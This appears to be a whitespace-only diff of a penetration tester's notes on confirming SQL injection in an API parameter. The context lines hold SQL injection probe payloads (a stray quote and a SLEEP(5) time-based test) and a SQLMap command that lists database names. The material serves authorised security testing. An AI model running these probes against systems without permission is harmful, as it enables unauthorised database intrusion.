@@ -167,10 +167,10 @@ My actual enterprise workflow:
 Step 1 — Manual discovery in Burp Repeater:
   Inject: GET /api/reports?ref_id=1'
   → Note error type (SQL syntax error = error-based possible)
-  
+
   Inject: GET /api/reports?ref_id=1 AND SLEEP(5)--
   → Note 5-second delay = time-based confirmed
-  
+
   Once manually confirmed → proceed to SQLMap
 
 Step 2 — SQLMap confirmation (--dbs only):
@@ -179,7 +179,7 @@ Step 2 — SQLMap confirmation (--dbs only):
     --dbs \
     --batch \
     --proxy=http://127.0.0.1:8080
-  
+
   → If SQLMap confirms injection and returns DB names = vulnerability confirmed
   → Screenshot: DB names returned = PoC ready
 
